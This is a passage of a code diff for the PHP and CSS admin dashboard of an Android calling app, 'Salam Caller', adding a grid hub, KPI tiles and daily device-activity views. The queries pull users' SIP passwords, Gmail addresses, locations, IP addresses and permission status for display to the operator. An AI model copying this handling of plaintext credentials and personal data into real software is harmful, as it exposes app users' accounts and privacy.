+}
+.launcher-title {
+    font-size: 13.5px;
+    font-weight: 800;
+    line-height: 1.25;
+}
+.launcher-sub {
+    font-size: 11.5px;
+    color: var(--muted);
+    font-weight: 600;
+    line-height: 1.3;
+}
+
+/* Drill-Down Back Bar inside Opened Modules */
+.module-back-bar {
+    position: sticky;
+    top: 66px;
+    z-index: 40;
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+    justify-content: space-between;
+    gap: 10px;
+    background: rgba(255, 255, 255, 0.92);
+    backdrop-filter: blur(12px);
+    border: 1px solid var(--border);
+    border-radius: 20px;
+    padding: 10px 14px;
+    margin-bottom: 14px;
+    box-shadow: 0 4px 16px rgba(15, 23, 42, 0.06);
+    animation: slideUpFade 0.25s ease both;
+}
+.back-grid-btn {
+    display: inline-flex;
+    align-items: center;
+    gap: 7px;
+    padding: 8px 14px;
+    border-radius: 999px;
+    border: none;
+    background: var(--blue);
+    color: #fff;
+    font-size: 12.5px;
+    font-weight: 800;
+    cursor: pointer;
+    box-shadow: 0 3px 10px rgba(11, 87, 208, 0.22);
+    transition: transform 0.15s ease, opacity 0.15s ease;
+}
+.back-grid-btn:hover { opacity: 0.94; transform: translateX(-2px); }
+.back-grid-btn:active { transform: scale(0.96); }
+
+/* Quick Module Jump Pills */
+.quick-dock-strip {
+    display: flex;
+    gap: 7px;
+    overflow-x: auto;
+    padding-bottom: 4px;
+    scrollbar-width: none;
+}
+.quick-dock-strip::-webkit-scrollbar { display: none; }
+.quick-dock-chip {
+    display: inline-flex;
+    align-items: center;
+    gap: 6px;
+    white-space: nowrap;
+    padding: 6px 12px;
+    border-radius: 999px;
+    border: 1px solid var(--border);
+    background: var(--surface-soft);
+    color: var(--text);
+    font-size: 12px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: all 0.14s ease;
+}
+.quick-dock-chip.active, .quick-dock-chip:hover {
+    background: var(--blue);
+    color: #fff;
     border-color: var(--blue);
-    background: rgba(11, 87, 208, 0.05);
 }
-.hub-tile span { font-size: 12.5px; font-weight: 700; line-height: 1.25; }
+
+/* Admin Hero Message Card */
+.admin-msg-hero {
+    background: linear-gradient(135deg, #0b57d0 0%, #1a73e8 55%, #5e5ce6 100%);
+    color: #fff;
+    border-radius: 24px;
+    padding: 18px 20px;
+    margin-bottom: 18px;
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+    justify-content: space-between;
+    gap: 14px;
+    box-shadow: 0 12px 28px rgba(11, 87, 208, 0.22);
+    animation: slideUpFade 0.3s ease both;
+}
+.admin-msg-hero h3 { margin: 0 0 4px; font-size: 15.5px; font-weight: 800; display: flex; align-items: center; gap: 8px; flex-wrap: wrap; }
+.admin-msg-hero p { margin: 0; font-size: 13px; color: rgba(255, 255, 255, 0.9); line-height: 1.45; }
+
+/* Live App Bell Message Preview Mockup */
+.msg-preview-phone {
+    background: linear-gradient(160deg, #0f172a 0%, #1e293b 100%);
+    border-radius: 26px;
+    padding: 18px;
+    color: #fff;
+    box-shadow: 0 14px 32px rgba(15, 23, 42, 0.22);
+    margin-bottom: 14px;
+}
+.msg-preview-card {
+    background: rgba(255, 255, 255, 0.98);
+    color: #0f172a;
+    border-radius: 18px;
+    padding: 14px 16px;
+    box-shadow: 0 8px 20px rgba(0, 0, 0, 0.25);
+}
 
 /* KPI Grid */
 .kpi-grid {
     display: grid;
-    grid-template-columns: repeat(auto-fit, minmax(195px, 1fr));
-    gap: 12px;
-    margin-bottom: 20px;
+    grid-template-columns: repeat(auto-fit, minmax(165px, 1fr));
+    gap: 10px;
+    margin-bottom: 18px;
 }
 .kpi-tile {
     background: var(--surface);
     border-radius: 22px;
-    padding: 16px;
+    padding: 15px;
     display: flex;
     flex-direction: column;
-    gap: 8px;
-    box-shadow: 0 2px 8px rgba(15, 23, 42, 0.04);
+    gap: 7px;
+    border: 1px solid rgba(226, 232, 240, 0.8);
+    box-shadow: 0 2px 10px rgba(15, 23, 42, 0.04);
+    cursor: pointer;
+    transition: transform 0.18s ease, box-shadow 0.18s ease;
 }
+.kpi-tile:hover { transform: translateY(-2px); box-shadow: 0 8px 20px rgba(15, 23, 42, 0.07); }
 .kpi-top { display: flex; align-items: center; justify-content: space-between; gap: 8px; }
-.kpi-num { font-size: 28px; font-weight: 800; font-variant-numeric: tabular-nums; line-height: 1.1; }
-.kpi-lbl { font-size: 12.5px; font-weight: 700; color: var(--muted); }
-.kpi-sub { font-size: 11.5px; color: var(--muted); }
+.kpi-num { font-size: 26px; font-weight: 800; font-variant-numeric: tabular-nums; line-height: 1.1; }
+.kpi-lbl { font-size: 12.5px; font-weight: 800; color: var(--text); }
+.kpi-sub { font-size: 11px; color: var(--muted); font-weight: 600; }
 
 /* Cards & Grids */
-.grid-2 { display: grid; grid-template-columns: repeat(auto-fit, minmax(340px, 1fr)); gap: 14px; }
-.grid-3 { display: grid; grid-template-columns: repeat(auto-fit, minmax(310px, 1fr)); gap: 14px; }
-.devices-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr)); gap: 14px; }
-.reports-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(305px, 1fr)); gap: 14px; }
+.grid-2 { display: grid; grid-template-columns: repeat(auto-fit, minmax(320px, 1fr)); gap: 14px; }
+.grid-3 { display: grid; grid-template-columns: repeat(auto-fit, minmax(290px, 1fr)); gap: 14px; }
+.devices-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(320px, 1fr)); gap: 14px; }
+.sip-card-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(320px, 1fr)); gap: 14px; }
+.daily-card-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(310px, 1fr)); gap: 14px; }
+.reports-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(290px, 1fr)); gap: 14px; }
 
 .card {
     background: var(--surface);
     border-radius: 24px;
     padding: 18px;
-    box-shadow: 0 2px 10px rgba(15, 23, 42, 0.04);
-    border: 1px solid rgba(226, 232, 240, 0.7);
+    box-shadow: 0 3px 12px rgba(15, 23, 42, 0.04);
+    border: 1px solid rgba(226, 232, 240, 0.85);
+}
+.module-sec:not(.hidden) {
+    animation: slideUpFade 0.28s cubic-bezier(0.22, 1, 0.36, 1) both;
 }
 .card-head {
     display: flex;
@@ -863,7 +1363,7 @@ body {
     align-items: center;
     justify-content: space-between;
     gap: 10px;
-    margin: 22px 0 12px;
+    margin: 6px 0 14px;
 }
 .sec-title {
     display: flex;
@@ -872,6 +1372,50 @@ body {
     margin: 0;
     font-size: 17px;
     font-weight: 800;
+}
+
+/* Date Group Header */
+.date-group-hdr {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 10px;
+    padding: 9px 14px;
+    border-radius: 16px;
+    background: rgba(11, 87, 208, 0.07);
+    color: var(--blue);
+    font-weight: 800;
+    font-size: 13.5px;
+    margin: 16px 0 10px;
+}
+
+/* Permission Chips */
+.perm-grid {
+    display: grid;
+    grid-template-columns: repeat(3, minmax(0, 1fr));
+    gap: 7px;
+}
+@media (max-width: 480px) {
+    .perm-grid { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+}
+.perm-chip {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    padding: 7px 9px;
+    border-radius: 12px;
+    font-size: 11.5px;
+    font-weight: 700;
+    border: 1px solid var(--border);
+}
+.perm-chip.granted {
+    background: rgba(30, 142, 62, 0.1);
+    border-color: rgba(30, 142, 62, 0.25);
+    color: #15803d;
+}
+.perm-chip.pending {
+    background: #f8fafc;
+    color: #64748b;
 }
 
 /* Pills & Switches */
@@ -890,6 +1434,7 @@ body {
 .pill-red { background: rgba(217, 48, 37, 0.13); color: var(--crimson); }
 .pill-amber { background: rgba(227, 116, 0, 0.14); color: var(--amber); }
 .pill-indigo { background: rgba(94, 92, 230, 0.13); color: var(--indigo); }
+.pill-cyan { background: rgba(0, 131, 143, 0.13); color: var(--cyan); }
 .pill-gray { background: #eef2f6; color: #475569; }
 
 .dot { width: 8px; height: 8px; border-radius: 50%; display: inline-block; }
@@ -904,7 +1449,7 @@ body {
 
 /* Forms */
 label { display: block; font-size: 12px; font-weight: 700; color: #374151; margin-bottom: 5px; }
-input[type="text"], input[type="url"], input[type="number"], input[type="password"], input[type="datetime-local"], textarea, select {
+input[type="text"], input[type="url"], input[type="number"], input[type="password"], input[type="datetime-local"], input[type="date"], textarea, select {
     width: 100%;
     padding: 10px 12px;
     border: 1px solid #d7e0ea;
@@ -1067,7 +1612,7 @@ textarea { min-height: 68px; resize: vertical; }
     display: flex;
     flex-direction: column;
     gap: 8px;
-    max-height: 250px;
+    max-height: 360px;
     overflow-y: auto;
 }
 .notif-hist-item {
@@ -1096,7 +1641,7 @@ textarea { min-height: 68px; resize: vertical; }
     transition: opacity 0.14s ease, transform 0.12s ease;
 }
 .btn:hover { opacity: 0.92; }
-.btn:active { transform: scale(0.98); }
+.btn:active { transform: scale(0.97); }
 .btn-sm { padding: 6px 12px; font-size: 12px; }
 .btn-soft { background: rgba(11, 87, 208, 0.1); color: var(--blue); }
 .btn-green { background: var(--emerald); color: #fff; }
@@ -1132,7 +1677,7 @@ textarea { min-height: 68px; resize: vertical; }
 .mini-cd-val { font-family: ui-monospace, SFMono-Regular, Menlo, monospace; font-size: 16px; font-weight: 800; color: var(--blue); }
 .mini-cd-lbl { font-size: 9.5px; font-weight: 700; color: var(--muted); }
 
-/* Device Grid Info Tiles (Matches Icon-Grid Aesthetic) */
+/* Device Grid Info Tiles */
 .info-tile-grid {
     display: grid;
     grid-template-columns: repeat(2, minmax(0, 1fr));
@@ -1148,11 +1693,11 @@ textarea { min-height: 68px; resize: vertical; }
     min-width: 0;
 }
 .info-tile-full { grid-column: 1 / -1; }
-.info-lbl { font-size: 10.5px; font-weight: 700; color: var(--muted); text-transform: uppercase; letter-spacing: 0.3px; }
+.info-lbl { font-size: 10px; font-weight: 700; color: var(--muted); text-transform: uppercase; letter-spacing: 0.3px; }
 .info-val { font-size: 12.5px; font-weight: 700; color: var(--text); white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
 .mono { font-family: ui-monospace, SFMono-Regular, Menlo, monospace; font-size: 11.5px; }
 
-/* Developer About 3x3 Pastel Tile Grid (Exact match to App!) */
+/* Developer About 3x3 Pastel Tile Grid */
 .dev-grid-3x3 {
     display: grid;
     grid-template-columns: repeat(3, minmax(0, 1fr));
@@ -1180,8 +1725,8 @@ textarea { min-height: 68px; resize: vertical; }
 .dev-tile-sub { font-size: 10.5px; color: var(--muted); overflow: hidden; text-overflow: ellipsis; max-width: 100%; white-space: nowrap; }
 
 /* Segmented controls */
-.seg-group { display: inline-flex; background: #e2e8f0; padding: 3px; border-radius: 999px; gap: 3px; }
-.seg-btn { border: none; background: transparent; color: #475569; font-size: 12px; font-weight: 700; padding: 6px 12px; border-radius: 999px; cursor: pointer; }
+.seg-group { display: inline-flex; background: #e2e8f0; padding: 3px; border-radius: 999px; gap: 3px; flex-wrap: wrap; }
+.seg-btn { border: none; background: transparent; color: #475569; font-size: 12px; font-weight: 700; padding: 6px 12px; border-radius: 999px; cursor: pointer; display: inline-flex; align-items: center; gap: 4px; }
 .seg-btn.active { background: #fff; color: var(--blue); box-shadow: 0 1px 4px rgba(15,23,42,0.1); }
 
 /* Table view fallback */
@@ -1190,7 +1735,7 @@ table { width: 100%; border-collapse: collapse; font-size: 12.5px; }
 th, td { text-align: left; padding: 9px 10px; border-bottom: 1px solid var(--border); white-space: nowrap; }
 th { font-size: 11px; color: var(--muted); text-transform: uppercase; background: #f8fafc; }
 
-/* Modal for Contact List Inspector */
+/* Modal */
 .modal-backdrop {
     position: fixed;
     inset: 0;
@@ -1202,7 +1747,7 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
     justify-content: center;
     padding: 16px;
 }
-.modal-backdrop.open { display: flex; }
+.modal-backdrop.open { display: flex; animation: slideUpFade 0.22s ease both; }
 .modal-card {
     width: 100%;
     max-width: 680px;
@@ -1214,22 +1759,6 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
     flex-direction: column;
     gap: 12px;
     box-shadow: 0 24px 48px rgba(15, 23, 42, 0.25);
-}
-.contacts-scroll {
-    overflow-y: auto;
-    display: grid;
-    grid-template-columns: repeat(auto-fill, minmax(220px, 1fr));
-    gap: 8px;
-    padding-right: 4px;
-}
-.contact-mini-tile {
-    background: var(--surface-soft);
-    border: 1px solid var(--border);
-    border-radius: 14px;
-    padding: 10px;
-    display: flex;
-    align-items: center;
-    gap: 9px;
 }
 
 /* Device & SIP Inspector Modal */
@@ -1284,13 +1813,8 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
     border-color: rgba(11, 87, 208, 0.35);
     background: #f8fafc;
 }
-.ins-cell-full {
-    grid-column: 1 / -1;
-}
-.ins-cell-left {
-    min-width: 0;
-    flex: 1;
-}
+.ins-cell-full { grid-column: 1 / -1; }
+.ins-cell-left { min-width: 0; flex: 1; }
 .ins-cell-lbl {
     font-size: 11px;
     font-weight: 700;
@@ -1321,18 +1845,10 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
     flex-shrink: 0;
     transition: all 0.15s ease;
 }
-.copy-btn-icon:hover {
-    background: var(--blue);
-    color: #fff;
-    border-color: var(--blue);
-}
-.copy-btn-icon.copied {
-    background: var(--emerald) !important;
-    color: #fff !important;
-    border-color: var(--emerald) !important;
-}
+.copy-btn-icon:hover { background: var(--blue); color: #fff; border-color: var(--blue); }
+.copy-btn-icon.copied { background: var(--emerald) !important; color: #fff !important; border-color: var(--emerald) !important; }
 
-/* Floating copy toast */
+/* Floating toast */
 .copy-toast {
     position: fixed;
     bottom: 24px;
@@ -1353,17 +1869,14 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
     pointer-events: none;
     transition: all 0.25s cubic-bezier(0.16, 1, 0.3, 1);
 }
-.copy-toast.show {
-    opacity: 1;
-    transform: translateY(0);
-}
+.copy-toast.show { opacity: 1; transform: translateY(0); }
 
-.alert { padding: 12px 16px; border-radius: 16px; margin-bottom: 14px; font-weight: 700; font-size: 13.5px; }
-.alert-ok { background: rgba(30,142,62,0.12); color: #15803d; }
-.alert-err { background: rgba(217,48,37,0.12); color: #b91c1c; }
+.alert { padding: 13px 18px; border-radius: 18px; margin-bottom: 14px; font-weight: 700; font-size: 13.5px; animation: slideUpFade 0.25s ease both; display: flex; align-items: center; gap: 10px; box-shadow: 0 4px 12px rgba(15,23,42,0.05); }
+.alert-ok { background: #ecfdf5; border: 1px solid #a7f3d0; color: #15803d; }
+.alert-err { background: #fef2f2; border: 1px solid #fecaca; color: #b91c1c; }
 
 .filter-bar { display: flex; flex-wrap: wrap; gap: 10px; align-items: center; }
-.filter-bar input, .filter-bar select { width: auto; min-width: 200px; margin-bottom: 0; flex: 1 1 200px; }
+.filter-bar input, .filter-bar select { width: auto; min-width: 190px; margin-bottom: 0; flex: 1 1 190px; }
 
 .auth-box { max-width: 440px; margin: 56px auto; padding: 26px; }
 .hidden { display: none !important; }
@@ -1477,18 +1990,25 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
 
 <header class="appbar">
     <div class="appbar-inner">
-        <div class="brand-row">
+        <div class="brand-row" onclick="if(typeof selectModule==='function')selectModule('home')">
             <img class="brand-avatar" src="developer_abdus_salam.png" alt="Abdus Salam">
             <div>
-                <h1 class="brand-title">Salam Caller • Control Center</h1>
-                <div class="brand-sub">Unified Grid Console v2.0 • Live Devices, Network Speed, SIP Accounts &amp; Bot Relay</div>
+                <h1 class="brand-title">
+                    <span>Salam Caller • Control Center</span>
+                    <span class="pill-v4">v4.0</span>
+                </h1>
+                <div class="brand-sub">Mobile Grid Console v4.0 • Daily Activity, SIP Accounts, Permissions &amp; Bot Relay</div>
             </div>
         </div>
         <div class="appbar-actions">
             <span class="live-clock-pill" id="headerClock"><?= icon_svg('clock', 14) ?> <span><?= date('d M Y • h:i:s A') ?></span></span>
             <?php if ($isAuthed): ?>
-                <button type="button" id="autoRefreshToggle" class="btn btn-soft btn-sm" onclick="toggleAutoRefresh()"><?= icon_svg('refresh', 14) ?> Live Poll: ON</button>
-                <a class="btn btn-outline btn-sm" href="admin.php"><?= icon_svg('refresh', 14) ?> Sync Page</a>
+                <button type="button" id="topBellBtn" class="nav-bell-btn" onclick="selectModule('daily')" title="New Device &amp; Alerts">
+                    <?= icon_svg('bell', 18) ?>
+                    <span id="topBellBadge" class="nav-bell-badge hidden">0</span>
+                </button>
+                <button type="button" class="btn btn-soft btn-sm" onclick="selectModule('home')"><?= icon_svg('home', 14) ?> Grid Hub</button>
+                <button type="button" id="autoRefreshToggle" class="btn btn-outline btn-sm" onclick="toggleAutoRefresh()"><?= icon_svg('refresh', 14) ?> Live Poll: ON</button>
                 <form method="post" style="margin:0;">
                     <input type="hidden" name="csrf_token" value="<?= h($token) ?>">
                     <input type="hidden" name="act" value="logout">
@@ -1576,8 +2096,8 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
 
         $updEnabled = get_setting($pdo, 'update_enabled', '0') === '1';
         $updForce = get_setting($pdo, 'update_force', '0') === '1';
-        $updCode = get_setting($pdo, 'update_version_code', '3');
-        $updName = get_setting($pdo, 'update_version_name', '3.0');
+        $updCode = get_setting($pdo, 'update_version_code', '4');
+        $updName = get_setting($pdo, 'update_version_name', '4.0');
         $updTitle = get_setting($pdo, 'update_title', 'New Update Available');
         $updMsg = get_setting($pdo, 'update_message', '');
         $updUrl = get_setting($pdo, 'update_download_url', '');
@@ -1606,9 +2126,73 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
         $sipRechargeUrlTemplate = get_setting($pdo, 'sip_recharge_url_template', 'https://{domain}/#recharge');
 
         // Query devices BEFORE building chat threads so model/SIP/serial always hydrate!
-        $devices = $pdo->query('SELECT * FROM devices ORDER BY device_serial ASC')->fetchAll();
-
+        $devices = $pdo->query('SELECT * FROM devices ORDER BY device_serial DESC')->fetchAll();
         $devicesInspectorData = build_devices_inspector_map($pdo, $devices, $cutoff);
+        $sipAccountCards = build_sip_accounts_cards($pdo, $devices, $cutoff);
+
+        $adminSeenSerial = (int)get_setting($pdo, 'admin_seen_serial', '0');
+        $maxDeviceSerial = 0;
+        $newDevicesCount = 0;
+        $todayDateStr = date('Y-m-d', $now);
+        $yesterdayDateStr = date('Y-m-d', $now - 86400);
+        $todayStartTs = strtotime($todayDateStr . ' 00:00:00');
+        $todayNewDevicesCount = 0;
+        $todayActiveDevicesCount = 0;
+        $sipLoggedInDevicesCount = 0;
+        foreach ($devices as $dRow) {
+            $ser = (int)$dRow['device_serial'];
+            $didTmp = (string)$dRow['device_id'];
+            if ($ser > $maxDeviceSerial) $maxDeviceSerial = $ser;
+            if ($ser > $adminSeenSerial) $newDevicesCount++;
+            if ((int)($dRow['installed_at'] ?? 0) >= $todayStartTs) $todayNewDevicesCount++;
+            if ((int)($dRow['last_seen_at'] ?? 0) >= $todayStartTs) $todayActiveDevicesCount++;
+            if (trim((string)($dRow['sip_username'] ?? '')) !== '' || !empty($devicesInspectorData[$didTmp]['sip_accounts'])) {
+                $sipLoggedInDevicesCount++;
+            }
+        }
+        $noSipDevicesCount = max(0, $totalDevices - $sipLoggedInDevicesCount);
+
+        // Daily activity rows + synthesized rows from devices for backward compatibility
+        $dailyActivityRows = [];
+        try {
+            $dailyActivityRows = $pdo->query('
+                SELECT da.*, d.device_serial, d.installed_at, d.android_version, d.is_online, d.active_call, d.sip_password, d.sip_port, d.sip_transport, d.sip_balance, d.gmail, d.location_text, d.contacts_count
+                FROM daily_device_activity da
+                LEFT JOIN devices d ON d.device_id = da.device_id
+                ORDER BY da.activity_date DESC, da.last_seen_at DESC
+                LIMIT 250
+            ')->fetchAll();
+        } catch (Throwable $ignored) {}
+        if (empty($dailyActivityRows) && !empty($devices)) {
+            foreach ($devices as $dRow) {
+                $ts = (int)($dRow['last_seen_at'] ?: $dRow['installed_at'] ?: $now);
+                $perms = build_device_permissions_flags($dRow);
+                $pNames = [];
+                foreach ($perms as $pk => $pv) {
+                    if ($pv) $pNames[] = ucfirst($pk);
+                }
+                $dailyActivityRows[] = [
+                    'device_id' => (string)$dRow['device_id'],
+                    'activity_date' => date('Y-m-d', $ts),
+                    'first_seen_at' => (int)($dRow['installed_at'] ?: $ts),
+                    'last_seen_at' => $ts,
+                    'login_count' => 1,
+                    'device_model' => (string)$dRow['device_model'],
+                    'app_version' => (string)$dRow['app_version'],
+                    'sip_username' => (string)$dRow['sip_username'],
+                    'sip_domain' => (string)$dRow['sip_server'],
+                    'sip_display_name' => (string)($dRow['sip_display_name'] ?? ''),
+                    'ip_address' => (string)($dRow['ip_address'] ?? ''),
+                    'network_info' => (string)($dRow['network_info'] ?? ''),
+                    'perms_summary' => implode(',', $pNames),
+                    'device_serial' => (int)$dRow['device_serial'],
+                    'installed_at' => (int)($dRow['installed_at'] ?? 0),
+                    'android_version' => (string)($dRow['android_version'] ?? ''),
+                    'is_online' => (int)($dRow['is_online'] ?? 0),
+                    'active_call' => (int)($dRow['active_call'] ?? 0),
+                ];
+            }
+        }
 
         // Live Chat threads grouped strictly per isolated device_id
         $chatStatsRows = $pdo->query("
@@ -1732,59 +2316,89 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
 
         $activeNotif = $pdo->query('SELECT * FROM notifications WHERE is_active = 1 ORDER BY id DESC LIMIT 1')->fetch();
         $notifHistoryRows = $pdo->query('SELECT * FROM notifications ORDER BY id DESC LIMIT 20')->fetchAll();
+        $notifDeliveryMap = [];
+        try {
+            foreach ($pdo->query('SELECT notif_id, COUNT(*) AS cnt FROM notification_deliveries GROUP BY notif_id')->fetchAll() as $ndRow) {
+                $notifDeliveryMap[(int)$ndRow['notif_id']] = (int)$ndRow['cnt'];
+            }
+        } catch (Throwable $ignored) {}
+        $activeNotifId = $activeNotif ? (int)$activeNotif['id'] : 0;
+        $activeNotifDelivered = $activeNotifId > 0 ? ($notifDeliveryMap[$activeNotifId] ?? 0) : 0;
+        $activeNotifPct = ($totalDevices > 0 && $activeNotifId > 0) ? min(100, (int)round(($activeNotifDelivered / $totalDevices) * 100)) : 0;
         $featureCatalog = feature_control_catalog();
     ?>
 
-        <!-- Unified Icon-Tile Control Dock (All inside ONE UI) -->
-        <div class="hub-grid" role="tablist" aria-label="Control center modules">
-            <button type="button" class="hub-tile active" data-module="all" onclick="selectModule('all', this)">
-                <span class="icon-badge" style="--c: var(--blue);"><?= icon_svg('grid', 20) ?></span>
-                <span>All Dashboard</span>
-            </button>
-            <button type="button" class="hub-tile" data-module="livechat" onclick="selectModule('livechat', this)">
-                <span class="icon-badge" style="--c: var(--emerald);"><?= icon_svg('message', 20) ?></span>
-                <span id="hubLiveChatLabel">Live Chat <?= $totalUnreadChat > 0 ? '(' . $totalUnreadChat . ' new)' : '' ?></span>
-            </button>
-            <button type="button" class="hub-tile" data-module="devices" onclick="selectModule('devices', this)">
-                <span class="icon-badge" style="--c: var(--emerald);"><?= icon_svg('devices', 20) ?></span>
-                <span id="hubDevicesLabel">Devices (<?= $totalDevices ?>)</span>
-            </button>
-            <button type="button" class="hub-tile" data-module="controls" onclick="selectModule('controls', this)">
-                <span class="icon-badge" style="--c: var(--amber);"><?= icon_svg('wrench', 20) ?></span>
-                <span>Maintenance &amp; Update</span>
-            </button>
-            <button type="button" class="hub-tile" data-module="features" onclick="selectModule('features', this)">
-                <span class="icon-badge" style="--c: var(--indigo);"><?= icon_svg('sliders', 20) ?></span>
-                <span>All Controls (<?= count($featureControls) ?>+)</span>
-            </button>
-            <button type="button" class="hub-tile" data-module="reports" onclick="selectModule('reports', this)">
-                <span class="icon-badge" style="--c: var(--cyan);"><?= icon_svg('activity', 20) ?></span>
-                <span id="hubReportsLabel">Bot Reports (<?= $tgCountTotal ?>)</span>
-            </button>
-            <button type="button" class="hub-tile" data-module="relay" onclick="selectModule('relay', this)">
-                <span class="icon-badge" style="--c: var(--tg);"><?= icon_svg('send', 20) ?></span>
-                <span>Telegram &amp; Lock</span>
-            </button>
-            <button type="button" class="hub-tile" data-module="developer" onclick="selectModule('developer', this)">
-                <span class="icon-badge" style="--c: var(--cobalt);"><?= icon_svg('user', 20) ?></span>
-                <span>Developer About</span>
-            </button>
+        <!-- Drill-Down Sticky Navigation Bar (Visible ONLY when inside a module) -->
+        <div id="moduleBackBar" class="module-back-bar hidden">
+            <div style="display:flex; align-items:center; gap:10px;">
+                <button type="button" class="back-grid-btn" onclick="selectModule('home')">
+                    <?= icon_svg('arrow-left', 15) ?> Back to Grid Hub
+                </button>
+                <strong id="activeModuleHeading" style="font-size:14.5px; font-weight:800;">Module</strong>
+            </div>
+            <div class="quick-dock-strip">
+                <button type="button" class="quick-dock-chip" data-quick-mod="daily" onclick="selectModule('daily')">Daily Devices</button>
+                <button type="button" class="quick-dock-chip" data-quick-mod="sip_accounts" onclick="selectModule('sip_accounts')">SIP Logins</button>
+                <button type="button" class="quick-dock-chip" data-quick-mod="permissions" onclick="selectModule('permissions')">Permissions</button>
+                <button type="button" class="quick-dock-chip" data-quick-mod="devices" onclick="selectModule('devices')">Live Devices</button>
+                <button type="button" class="quick-dock-chip" data-quick-mod="livechat" onclick="selectModule('livechat')">Live Chat</button>
+                <button type="button" class="quick-dock-chip" data-quick-mod="controls" onclick="selectModule('controls')">Maint &amp; Update</button>
+                <button type="button" class="quick-dock-chip" data-quick-mod="notifications" onclick="selectModule('notifications')">Admin Message</button>
+                <button type="button" class="quick-dock-chip" data-quick-mod="features" onclick="selectModule('features')">App Controls</button>
+            </div>
         </div>
 
-        <!-- KPI Stats Grid (Zero Heavy Storage — Counts Only) -->
-        <section class="module-sec" data-sec="overview">
+        <!-- HOME GRID HUB (Clean Mobile Grid View — Tap Any Icon to Open Inside!) -->
+        <section id="home" class="module-sec" data-sec="home">
+            <!-- Stylish Admin Broadcast Status Banner -->
+            <div class="admin-msg-hero">
+                <div style="min-width:0; flex:1 1 280px;">
+                    <h3>
+                        <?= icon_svg('sparkles', 18) ?>
+                        <span><?= $activeNotif ? ('Live Admin Message: ' . h((string)$activeNotif['title'])) : 'Salam Caller Control Center v4.0' ?></span>
+                        <?php if ($activeNotif): ?>
+                            <span id="heroNotifDeliveryPill" class="pill" style="background:rgba(255,255,255,0.22); color:#fff;">
+                                Delivered: <?= $activeNotifDelivered ?> / <?= $totalDevices ?> Devices (<?= $activeNotifPct ?>%)
+                            </span>
+                        <?php endif; ?>
+                        <?php if ($maintEnabled): ?><span class="pill pill-amber" style="background:#fff; color:var(--amber);">MAINTENANCE ON</span><?php endif; ?>
+                        <?php if ($updEnabled): ?><span class="pill pill-green" style="background:#fff; color:var(--emerald);">UPDATE v<?= h($updName) ?> ON</span><?php endif; ?>
+                    </h3>
+                    <p>
+                        <?= $activeNotif ? h((string)$activeNotif['message']) : 'Tap any icon tile below to inspect Daily Devices, SIP Account Logins, App Permissions, Live Chat, or Remote Controls.' ?>
+                    </p>
+                </div>
+                <div style="display:flex; gap:8px; flex-wrap:wrap; align-items:center;">
+                    <?php if ($newDevicesCount > 0): ?>
+                        <button type="button" id="homeNewDevAlertBtn" class="btn btn-sm" style="background:#fff; color:var(--crimson); box-shadow:0 4px 12px rgba(0,0,0,0.15);" onclick="selectModule('daily')">
+                            <?= icon_svg('bell', 14) ?> <span id="homeNewDevText"><?= $newDevicesCount ?> New Device<?= $newDevicesCount > 1 ? 's' : '' ?></span>
+                        </button>
+                    <?php endif; ?>
+                    <button type="button" class="btn btn-sm" style="background:rgba(255,255,255,0.2); color:#fff; border:1px solid rgba(255,255,255,0.35);" onclick="selectModule('notifications')">
+                        <?= icon_svg('megaphone', 14) ?> Edit Admin Message
+                    </button>
+                </div>
+            </div>
+
+            <!-- Global Quick Search across Grid Modules -->
+            <div class="global-search-wrap">
+                <span class="global-search-icon"><?= icon_svg('search', 18) ?></span>
+                <input type="text" id="globalHubSearch" placeholder="Search menu tools (e.g. Daily, SIP Password, Permissions, Maintenance, Update, Chat, Bot)..." oninput="filterLauncherGrid()">
+            </div>
+
+            <!-- Compact Live KPI Strip -->
             <div class="kpi-grid">
-                <div class="kpi-tile">
+                <div class="kpi-tile" onclick="selectModule('devices')">
                     <div class="kpi-top">
                         <span class="icon-badge icon-badge-sm" style="--c: var(--blue);"><?= icon_svg('devices', 16) ?></span>
-                        <span class="pill pill-blue">Installed</span>
+                        <span class="pill pill-blue"><span id="kpiTodayNewSub"><?= $todayNewDevicesCount ?></span> new today</span>
                     </div>
                     <div class="kpi-num" id="kpiTotalDevices" style="color:var(--blue);"><?= $totalDevices ?></div>
                     <div class="kpi-lbl">Total Devices</div>
-                    <div class="kpi-sub">Unique Android installs</div>
+                    <div class="kpi-sub"><span id="kpiSipSplitSub"><?= $sipLoggedInDevicesCount ?> SIP Logged In • <?= $noSipDevicesCount ?> No SIP</span></div>
                 </div>
 
-                <div class="kpi-tile">
+                <div class="kpi-tile" onclick="selectModule('devices')">
                     <div class="kpi-top">
                         <span class="icon-badge icon-badge-sm" style="--c: var(--emerald);"><?= icon_svg('wifi', 16) ?></span>
                         <span class="pill pill-green" id="kpiOnlineBadge"><?= $onlineDevices ?> Live</span>
@@ -1794,46 +2408,572 @@ th { font-size: 11px; color: var(--muted); text-transform: uppercase; background
                         <span id="kpiOfflineNum" style="font-size:17px; color:var(--muted);">/ <?= $offlineDevices ?></span>
                     </div>
                     <div class="kpi-lbl">Online / Offline</div>
-                    <div class="kpi-sub">Active within 90 seconds</div>
+                    <div class="kpi-sub"><span id="kpiTodayActiveSub"><?= $todayActiveDevicesCount ?></span> active today</div>
                 </div>
 
-                <div class="kpi-tile">
+                <div class="kpi-tile" onclick="selectModule('sip_accounts')">
+                    <div class="kpi-top">
